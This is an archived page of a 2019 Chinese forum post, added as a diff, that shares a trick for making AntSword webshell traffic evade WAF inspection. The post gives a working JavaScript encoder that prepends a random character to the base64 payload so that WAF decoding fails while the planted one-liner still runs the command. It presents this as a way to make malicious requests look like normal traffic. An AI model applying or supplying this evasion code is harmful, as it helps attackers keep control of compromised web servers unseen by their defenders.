@@ -1,0 +1,165 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>分享一个AntSword过waf的小技巧</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>分享一个AntSword过waf的小技巧</h1>
+
+<div class="meta">
+
+作者：kylinking
+
+<br>
+
+发布时间：2019-01-02 17:00:46
+
+<br>
+
+浏览：8285
+
+&nbsp;&nbsp;
+
+评论：53
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">分享一个AntSword过waf的小技巧</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2019-01-02 17:00:46</span>
+<span class="meta_comments"><a href="articles-49320.html#comments">53</a></span>
+                        <span class="meta_author"><a href="members-profile-11951.html" title="kylinking" rel="author" class="article-meta-data"><i class="fa fa-user"></i>kylinking</a></span>
+                        <span class="meta_eyes">8285</span>
+                        <span class="meta_thumbs_up">4</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">AntSword支持multipart之后可扩展性更强了，这里分享一个小技巧可以绕过基于流量的恶意请求检测<br>
+关于如何隐藏eval关键字可以参考@y35u的文章<br>
+<a href="https://www.t00ls.com/thread-49256-1-2.html" target="_blank">https://www.t00ls.com/thread-49256-1-2.html</a><br>
+<br>
+我们知道base64解码时是从头开始4位4位解的，所以绕过点就是在原始base64 payload前增加几个字符，目的是打破4的倍数使base64无法正常解码，这样遇到尝试解码的waf会解码失败，而我们的一句话则可以忽略增加的几个字符<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1901/19010216536aa0afe780d1d3b5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1901/19010216536aa0afe780d1d3b5.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1901/19010216530162a0d70bc4bcf8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1901/19010216530162a0d70bc4bcf8.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+修改起来也很简单，主要就是生成一个随机的字符加在原始payload之前，再在一句话客户端忽略第一个字符。<div id="code0"><pre><code class="javascript">module.exports = (pwd, data) =&gt; {<br>
+&nbsp;&nbsp;// ##########&nbsp; &nbsp; 请在下方编写你自己的代码&nbsp; &nbsp;###################<br>
+&nbsp;&nbsp;// 以下代码为 PHP Base64 样例<br>
+<br>
+&nbsp;&nbsp;// 生成一个随机字符<br>
+&nbsp;&nbsp;var random = String.fromCharCode(Math.floor(Math.random() * 26) + 65); <br>
+&nbsp;&nbsp;// 原有的 payload 在 data['_']中<br>
+<br>
+&nbsp;&nbsp;// shell 在接收到 payload 后，先处理 pwd 参数下的内容，<br>
+&nbsp;&nbsp;data[pwd] = random + new Buffer(data['_']).toString('base64');<br>
+<br>
+&nbsp;&nbsp;// ##########&nbsp; &nbsp; 请在上方编写你自己的代码&nbsp; &nbsp;###################<br>
+<br>
+&nbsp;&nbsp;// 删除 _ 原有的payload<br>
+&nbsp;&nbsp;delete data['_'];<br>
+&nbsp;&nbsp;// 返回编码器处理后的 payload 数组<br>
+&nbsp;&nbsp;return data;<br>
+}</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1901/1901021659b3bf6617f32f2587.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1901/1901021659b3bf6617f32f2587.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+光从流量上是看不出正常流量还是恶意流量的，再增加点迷惑性参数就更隐蔽了。<br>
+<br>
+一点小想法，抛砖引玉。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-11951.html"><span>kylinking</span></a><span class="posts">12篇文章</span><span class="posts">52篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
